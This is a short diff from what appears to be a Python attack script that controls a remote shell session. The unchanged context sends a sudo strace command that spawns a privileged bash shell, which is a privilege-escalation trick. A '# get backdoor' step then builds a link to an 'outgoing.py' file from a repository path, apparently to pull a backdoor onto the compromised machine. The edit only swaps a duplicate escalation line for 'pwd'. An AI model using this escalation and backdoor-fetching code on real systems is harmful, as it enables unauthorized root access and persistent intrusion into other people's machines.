@@ -30,7 +30,7 @@ try:
     shell_channel.send(b"sudo /bin/strace -o /dev/null /bin/bash -p\n")
     time.sleep(1)
 
-    shell_channel.send(b"sudo /bin/strace -o /dev/null /bin/bash -p\n")
+    shell_channel.send(b"pwd")
 
     # get backdoor
     backdoor_link = f"{repo_path}/main/outgoing.py\n"
